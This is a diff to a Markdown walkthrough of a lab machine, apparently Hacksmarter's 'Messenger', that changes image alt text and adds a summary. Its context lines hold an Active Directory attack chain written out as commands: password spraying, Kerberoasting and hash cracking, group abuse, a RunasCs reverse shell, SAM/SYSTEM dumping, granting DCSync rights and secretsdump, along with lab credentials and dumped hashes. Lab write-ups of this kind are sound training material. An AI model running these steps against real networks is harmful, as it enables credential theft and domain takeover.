@@ -1,5 +1,6 @@
 ---
 title: Messenger Walkthrough - Hacksmarter
+description: "Messenger Hacksmarter walkthrough: Bloodhound, password spraying, SAM/SYSTEM dumping, ligolo pivoting and DCSync to reach admin on the domain controller."
 date: 2026-12-08 00:00:00 +0000
 categories: [Active Directory]
 tags: [Windows, Privilege Escalation, DLL hijacking, Bloodhound]
@@ -7,7 +8,7 @@ media_subpath: /assets/img/messenger-walkthrough/
 render_with_liquid: false
 ---
 
-![alt text](image.png)
+![Overview - Messenger walkthrough, screenshot 1](image.png){: width="417" height="427" }
 
 ---
 ## Scope
@@ -68,10 +69,10 @@ render_with_liquid: false
 for i in 10.0.22.101 10.0.25.70 10.0.27.145;do mkdir $i; done;
 ```
 
-![alt text](image-1.png)
+![Prepare Directories - Messenger walkthrough, screenshot 2](image-1.png){: width="685" height="144" }
 ### Start Bloodhound
 
-![alt text](image-2.png)
+![Start Bloodhound - Messenger walkthrough, screenshot 3](image-2.png){: width="956" height="428" }
 
 ---
 # Starting of Walkthrough
@@ -413,39 +414,39 @@ OS and Service detection performed. Please report any incorrect results at https
 for i in 10.0.22.101 10.0.25.70 10.0.27.145;do nxc smb $i -u 'kyoma' -p 'FutureGadget17';done;
 ```
 
-![alt text](image-3.png)
+![List all users in DC - Messenger walkthrough, screenshot 4](image-3.png){: width="943" height="229" }
 
 ```
 nxc smb 10.0.22.101 -u 'kyoma' -p 'FutureGadget17' --users-export user.txt
 ```
 
-![alt text](image-4.png)
+![List all users in DC - Messenger walkthrough, screenshot 5](image-4.png){: width="949" height="483" }
 ## Generate Hosts File
 
 ```
 for i in 10.0.22.101 10.0.25.70 10.0.27.145;do nxc smb $i -u 'kyoma' -p 'FutureGadget17' --generate-hosts-file $i/hosts.txt;done;
 ```
 
-![alt text](image-5.png)
+![Generate Hosts File - Messenger walkthrough, screenshot 6](image-5.png){: width="938" height="248" }
 
 ```
 cat 10.0.22.101/hosts.txt && cat 10.0.25.70/hosts.txt && cat 10.0.27.145/hosts.txt 
 cat /etc/hosts
 ```
 
-![alt text](image-6.png)
+![Generate Hosts File - Messenger walkthrough, screenshot 7](image-6.png){: width="929" height="490" }
 ## Active Directory Data Exfiltration via Bloodhound-Python
 
 ```
 bloodhound-python -u 'kyoma' -p 'FutureGadget17' -d 'sern.local' -ns 10.0.22.101 -c ALL --zip --dns-tcp
 ```
 
-![alt text](image-7.png)
+![Active Directory Data Exfiltration via Bloodhound-Python - Messenger walkthrough, screenshot 8](image-7.png){: width="940" height="450" }
 ## Bloodhound Analysis
 
 No luck here
 
-![alt text](image-8.png)
+![Bloodhound Analysis - Messenger walkthrough, screenshot 9](image-8.png){: width="1587" height="833" }
 
 ## Using Kerbrute
 
@@ -453,21 +454,21 @@ No luck here
 kerbrute userenum -d sern.local --dc DC01.sern.local user.txt
 ```
 
-![alt text](image-9.png)
+![Using Kerbrute - Messenger walkthrough, screenshot 10](image-9.png){: width="807" height="411" }
 ## ASRep Roasting (Didn't work)
 
 ```
 impacket-GetNPUsers sern.local/ -dc-ip 10.0.22.101 -usersfile user.txt -outputfile asrep_hash.txt
 ```
 
-![alt text](image-10.png)
+![ASRep Roasting (Didn't work) - Messenger walkthrough, screenshot 11](image-10.png){: width="930" height="247" }
 ## Kerberoasting
 
 ```
 impacket-GetUserSPNs -request -dc-ip 10.0.22.101 sern.local/kyoma:[REDACTED]
 ```
 
-![alt text](image-11.png)
+![Kerberoasting - Messenger walkthrough, screenshot 12](image-11.png){: width="958" height="695" }
 
 ```
 echo '[REDACTED]' > hash.txt
@@ -475,16 +476,16 @@ echo '[REDACTED]' > hash.txt
 john hash.txt -w=/usr/share/wordlists/rockyou.txt 
 ```
 
-![alt text](image-12.png)
+![Kerberoasting - Messenger walkthrough, screenshot 13](image-12.png){: width="949" height="641" }
 ## Analysing Bloodhound
 
-![alt text](image-13.png)
+![Analysing Bloodhound - Messenger walkthrough, screenshot 14](image-13.png){: width="1614" height="730" }
 
 Ok at first i thought what is File Management, but after some enumeration I found out it is nothing but smb server access.
 
 So `svc_backup` has GenericWrite access over File Management groups, meaning `svc_backup` can add any user in the File Management groups, but the group itself has no members.
 
-![alt text](image-14.png)
+![Analysing Bloodhound - Messenger walkthrough, screenshot 15](image-14.png){: width="845" height="508" }
 
 Let's add `svc_backup` in the group.
 
@@ -492,20 +493,20 @@ Let's add `svc_backup` in the group.
 net rpc group addmem "File Management" "svc_backup" -U "sern.local"/"svc_backup"%[REDACTED] -S DC01.sern.local
 ```
 
-![alt text](image-15.png)
+![Analysing Bloodhound - Messenger walkthrough, screenshot 16](image-15.png){: width="953" height="141" }
 ## Checking `svc_backup` privileges on all IPs.
 
 DC01
 
-![alt text](image-16.png)
+![Checking svc_backup privileges on all IPs - Messenger walkthrough, screenshot 17](image-16.png){: width="945" height="276" }
 
 FILESRV01 (We know where we want to go now).
 
-![alt text](image-17.png)
+![Checking svc_backup privileges on all IPs - Messenger walkthrough, screenshot 18](image-17.png){: width="962" height="280" }
 
 MSGSRV01
 
-![alt text](image-18.png)
+![Checking svc_backup privileges on all IPs - Messenger walkthrough, screenshot 19](image-18.png){: width="939" height="222" }
 
 ## Go for FILESRV01 and take access or enumerate smb shares to find something meaningful.
 
@@ -515,59 +516,59 @@ for i in smb winrm;do nxc $i 10.0.25.70 -u user.txt -p pass.txt --continue-on-su
 
 Found Nothing
 
-![alt text](image-19.png)
+![Go for FILESRV01 and take access or enumerate smb shares to find - Messenger walkthrough, screenshot 20](image-19.png){: width="946" height="892" }
 ### Smbclient access over FILESRV01
 
 Since we have READ,WRITE access over C$ i already tried SAM and SYSTEM dumping but it doesn't work for me.
 
-![alt text](image-20.png)
+![Smbclient access over FILESRV01 - Messenger walkthrough, screenshot 21](image-20.png){: width="711" height="432" }
 
 We were given with 2 full rights share let's enumerate all the content.
 ### NTLM Relay attack
 
-![alt text](image-21.png)
+![NTLM Relay attack - Messenger walkthrough, screenshot 22](image-21.png){: width="960" height="339" }
 
-![alt text](image-22.png)
+![NTLM Relay attack - Messenger walkthrough, screenshot 23](image-22.png){: width="960" height="799" }
 
 ### NTLM Theft
 
-![alt text](image-23.png)
+![NTLM Theft - Messenger walkthrough, screenshot 24](image-23.png){: width="931" height="553" }
 
-![alt text](image-24.png)
+![NTLM Theft - Messenger walkthrough, screenshot 25](image-24.png){: width="736" height="122" }
 
-![alt text](image-25.png)
+![NTLM Theft - Messenger walkthrough, screenshot 26](image-25.png){: width="954" height="878" }
 
 ### Share Enuemration
 
 DEV share
 
-![alt text](image-26.png)
+![Share Enuemration - Messenger walkthrough, screenshot 27](image-26.png){: width="952" height="406" }
 
 HR share
 
-![alt text](image-27.png)
+![Share Enuemration - Messenger walkthrough, screenshot 28](image-27.png){: width="954" height="405" }
 #### Enumeration 
 
 Found one password.
 
-![alt text](image-28.png)
+![Enumeration - Messenger walkthrough, screenshot 29](image-28.png){: width="796" height="385" }
 
 ## Password Spraying
 
 ```
 for i in smb winrm ldap; do nxc $i 10.0.25.70 -u user.txt -p [Redacted]; done;
 ```
-![alt text](image-29.png)
+![Password Spraying - Messenger walkthrough, screenshot 30](image-29.png){: width="953" height="247" }
 
 And yes now we have proper windows shell access because of nae user.
 
-![alt text](image-30.png)
+![Password Spraying - Messenger walkthrough, screenshot 31](image-30.png){: width="952" height="418" }
 
 Alternatively i have added `user:pass` the scan over all IPs. Now let's take evil-winrm access
 
-![alt text](image-31.png)
+![Password Spraying - Messenger walkthrough, screenshot 32](image-31.png){: width="950" height="300" }
 
-![alt text](image-32.png)
+![Password Spraying - Messenger walkthrough, screenshot 33](image-32.png){: width="887" height="382" }
 
 ## Use `runasc` to login as `svc_backup`
 
@@ -579,43 +580,43 @@ We now have two options
 
 Let's upload the runacs.exe, 
 
-![alt text](image-33.png)
+![Use runasc to login as svc_backup - Messenger walkthrough, screenshot 34](image-33.png){: width="772" height="168" }
 
-![alt text](image-34.png)
+![Use runasc to login as svc_backup - Messenger walkthrough, screenshot 35](image-34.png){: width="944" height="171" }
 
-![alt text](image-35.png)
+![Use runasc to login as svc_backup - Messenger walkthrough, screenshot 36](image-35.png){: width="945" height="184" }
 
 Nothing serious here i just wanted to check whether some credentials are saved here or not.
 
-![alt text](image-36.png)
+![Use runasc to login as svc_backup - Messenger walkthrough, screenshot 37](image-36.png){: width="408" height="130" }
 
 ```
 ./RunasCs.exe svc_backup ibm.2000 -d sern.local "C:\temp\shell.exe"
 ```
 
-![alt text](image-37.png)
+![Use runasc to login as svc_backup - Messenger walkthrough, screenshot 38](image-37.png){: width="960" height="90" }
 
-![alt text](image-38.png)
+![Use runasc to login as svc_backup - Messenger walkthrough, screenshot 39](image-38.png){: width="942" height="307" }
 
 OMG again
 
-![alt text](image-39.png)
+![Use runasc to login as svc_backup - Messenger walkthrough, screenshot 40](image-39.png){: width="716" height="218" }
 
-![alt text](image-40.png)
+![Use runasc to login as svc_backup - Messenger walkthrough, screenshot 41](image-40.png){: width="967" height="523" }
 
 Here i will tell you something since we don't have any privileges, but i can't understand then why nxc shows READ,WRITE access over svc_backup account, something is not adding up because this user has READ,WRITE over C$ (default share) meaning svc_backup has all neccessary privileges there.
 
 So again we use runasc but with some tweeks like whether uac is not letting us access the user full potential.
 
-![alt text](image-41.png)
+![Use runasc to login as svc_backup - Messenger walkthrough, screenshot 42](image-41.png){: width="943" height="157" }
 
 We get the reverse shell.
 
-![alt text](image-42.png)
+![Use runasc to login as svc_backup - Messenger walkthrough, screenshot 43](image-42.png){: width="956" height="287" }
 
 Ok now we can see the `svc_backup` has `SeBackupPrivileges` and `SeRestorePrivileges`. We might think that importing SAM and SYSTEM is impossible, but here's a catch because the privileges are disabled it doesn't mean we cannot use it.
 
-![alt text](image-43.png)
+![Use runasc to login as svc_backup - Messenger walkthrough, screenshot 44](image-43.png){: width="873" height="279" }
 
 I will use `/temp` directory to store SAM and SYSTEM. Now we get 2 options to download the file.
 * Via evil-winrm (Slow)
@@ -626,139 +627,139 @@ We will try both
 
 1. Via Evil-Winrm
 
-![alt text](image-44.png)
+![Exfiltrating SAM and SYSTEM file via 2 methods - Messenger walkthrough, screenshot 45](image-44.png){: width="520" height="177" }
 
-![alt text](image-45.png)
+![Exfiltrating SAM and SYSTEM file via 2 methods - Messenger walkthrough, screenshot 46](image-45.png){: width="725" height="218" }
 
-![alt text](image-46.png)
+![Exfiltrating SAM and SYSTEM file via 2 methods - Messenger walkthrough, screenshot 47](image-46.png){: width="934" height="217" }
 
 2. via smbclient
 
-![alt text](image-47.png)
+![Exfiltrating SAM and SYSTEM file via 2 methods - Messenger walkthrough, screenshot 48](image-47.png){: width="855" height="461" }
 
-![alt text](image-48.png)
+![Exfiltrating SAM and SYSTEM file via 2 methods - Messenger walkthrough, screenshot 49](image-48.png){: width="963" height="235" }
 
-![alt text](image-49.png)
+![Exfiltrating SAM and SYSTEM file via 2 methods - Messenger walkthrough, screenshot 50](image-49.png){: width="949" height="168" }
 
-![alt text](image-50.png)
+![Exfiltrating SAM and SYSTEM file via 2 methods - Messenger walkthrough, screenshot 51](image-50.png){: width="906" height="367" }
 
 ## Impacket-Secretdump to get Administrator hashes.
 
-![alt text](image-51.png)
+![Impacket-Secretdump to get Administrator hashes - Messenger walkthrough, screenshot 52](image-51.png){: width="897" height="253" }
 ## Shell as Moeka
 
 On FILESRV01
 
-![alt text](image-52.png)
+![Shell as Moeka - Messenger walkthrough, screenshot 53](image-52.png){: width="947" height="743" }
 
-![alt text](image-53.png)
+![Shell as Moeka - Messenger walkthrough, screenshot 54](image-53.png){: width="943" height="577" }
 
 On MSGSRV01
 
-![alt text](image-54.png)
+![Shell as Moeka - Messenger walkthrough, screenshot 55](image-54.png){: width="956" height="643" }
 
 Got Winrm access
 
-![alt text](image-55.png)
+![Shell as Moeka - Messenger walkthrough, screenshot 56](image-55.png){: width="954" height="443" }
 
-![alt text](image-56.png)
+![Shell as Moeka - Messenger walkthrough, screenshot 57](image-56.png){: width="961" height="284" }
 ### Privilege Escalation
 
-![alt text](image-57.png)
+![Privilege Escalation - Messenger walkthrough, screenshot 58](image-57.png){: width="961" height="426" }
 
 Exporting PrivescCheck to the MSGSRV01
 
-![alt text](image-58.png)
+![Privilege Escalation - Messenger walkthrough, screenshot 59](image-58.png){: width="827" height="185" }
 
 Initiated Privesccheck on MSGSRV01
 
-![alt text](image-59.png)
+![Privilege Escalation - Messenger walkthrough, screenshot 60](image-59.png){: width="753" height="449" }
 
 Didn't work, but found something
 
-![alt text](image-60.png)
+![Privilege Escalation - Messenger walkthrough, screenshot 61](image-60.png){: width="927" height="466" }
 
-![alt text](image-61.png)
+![Privilege Escalation - Messenger walkthrough, screenshot 62](image-61.png){: width="748" height="171" }
 
 Fuzzing via nxc
 
 SMB
 
-![alt text](image-62.png)
+![Privilege Escalation - Messenger walkthrough, screenshot 63](image-62.png){: width="944" height="165" }
 
-![alt text](image-63.png)
+![Privilege Escalation - Messenger walkthrough, screenshot 64](image-63.png){: width="929" height="262" }
 
-![alt text](image-64.png)
+![Privilege Escalation - Messenger walkthrough, screenshot 65](image-64.png){: width="951" height="161" }
 
-![alt text](image-65.png)
+![Privilege Escalation - Messenger walkthrough, screenshot 66](image-65.png){: width="948" height="143" }
 
 Winrm
 
-![alt text](image-66.png)
+![Privilege Escalation - Messenger walkthrough, screenshot 67](image-66.png){: width="947" height="190" }
 
 Ok now we have everything now, so nothing adds up anything its just a loop.
 
 What to do? Let's try the classic netstat -ano
 ### Output Messenger Server
 
-![alt text](image-67.png)
+![Output Messenger Server - Messenger walkthrough, screenshot 68](image-67.png){: width="813" height="234" }
 
 Ok this also didn't help. But we saw an `Output Messenger Server` file in Program Files. Let's access it.
 
-![alt text](image-68.png)
+![Output Messenger Server - Messenger walkthrough, screenshot 69](image-68.png){: width="960" height="229" }
 
 Ok so we cannot access this file as well. Good Good.
 
 Let's search what `Output Messenger Server` is by a simple google search.
 
-![alt text](image-69.png)
+![Output Messenger Server - Messenger walkthrough, screenshot 70](image-69.png){: width="1920" height="619" }
 
 Ok so **Output Messenger Server** is a self-hosted, on-premises workplace chat and collaboration server developed by Srimax Software System.
 
 Let's see the how it is installed, and which port does it use.
 
-![alt text](image-70.png)
+![Output Messenger Server - Messenger walkthrough, screenshot 71](image-70.png){: width="1920" height="690" }
 
 Lets check if 14121 is in netstat output or not.
 
-![alt text](image-71.png)
+![Output Messenger Server - Messenger walkthrough, screenshot 72](image-71.png){: width="740" height="297" }
 
 This is not visible in our Nmap port scanning means we need to perform Port forwarding.
 
 > [!NOTE] Local Port Forwarding via Ligolo
 > [Hacking Articles Port Forwarding](https://www.hackingarticles.in/a-detailed-guide-on-ligolo-ng/)
 
-![alt text](image-72.png)
+![Output Messenger Server - Messenger walkthrough, screenshot 73](image-72.png){: width="957" height="305" }
 
-![alt text](image-73.png)
+![Output Messenger Server - Messenger walkthrough, screenshot 74](image-73.png){: width="949" height="472" }
 
-![alt text](image-74.png)
+![Output Messenger Server - Messenger walkthrough, screenshot 75](image-74.png){: width="1206" height="489" }
 
-![alt text](image-75.png)
+![Output Messenger Server - Messenger walkthrough, screenshot 76](image-75.png){: width="783" height="283" }
 
-![alt text](image-76.png)
+![Output Messenger Server - Messenger walkthrough, screenshot 77](image-76.png){: width="1920" height="607" }
 
-![alt text](image-77.png)
+![Output Messenger Server - Messenger walkthrough, screenshot 78](image-77.png){: width="1920" height="599" }
 
 and moeka creds worked
 
-![alt text](image-78.png)
+![Output Messenger Server - Messenger walkthrough, screenshot 79](image-78.png){: width="649" height="97" }
 
-![alt text](image-79.png)
+![Output Messenger Server - Messenger walkthrough, screenshot 80](image-79.png){: width="1920" height="540" }
 
 Here we found Braun credentials.
 
-![alt text](image-80.png)
+![Output Messenger Server - Messenger walkthrough, screenshot 81](image-80.png){: width="1920" height="913" }
 
 Now with the updated creds lets do fuzzing via nxc
 
-![alt text](image-81.png)
+![Output Messenger Server - Messenger walkthrough, screenshot 82](image-81.png){: width="1504" height="602" }
 
-![alt text](image-82.png)
+![Output Messenger Server - Messenger walkthrough, screenshot 83](image-82.png){: width="1169" height="174" }
 
-![alt text](image-83.png)
+![Output Messenger Server - Messenger walkthrough, screenshot 84](image-83.png){: width="959" height="624" }
 
-![alt text](image-84.png)
+![Output Messenger Server - Messenger walkthrough, screenshot 85](image-84.png){: width="1584" height="719" }
 
 ## DCSync Attack
 
@@ -776,13 +777,13 @@ impacket-dacledit \
 impacket-dacledit -action write -rights 'DCSync' -principal 'braun' -target-dn 'DC=SERN,DC=LOCAL' 'sern.local'/'braun':'ILov3CRTBr4unTube!'
 ```
 
-![alt text](image-85.png)
+![DCSync Attack - Messenger walkthrough, screenshot 86](image-85.png){: width="959" height="208" }
 
 ```
 impacket-secretsdump sern.local/braun:'ILov3CRTBr4unTube!'@DC01.sern.local
 ```
 
-![alt text](image-86.png)
+![DCSync Attack - Messenger walkthrough, screenshot 87](image-86.png){: width="958" height="310" }
 
 ```
 ──(root㉿kali)-[/home/kali/HackingPlatforms/hacksmart/Messenger]
@@ -840,6 +841,6 @@ MSGSRV01$:des-cbc-md5:52fd6efbadc7ec2a
 
 Shell as Administrator on DC
 
-![alt text](image-87.png)
+![DCSync Attack - Messenger walkthrough, screenshot 88](image-87.png){: width="949" height="320" }
 
-![alt text](image-88.png)
+![DCSync Attack - Messenger walkthrough, screenshot 89](image-88.png){: width="847" height="323" }
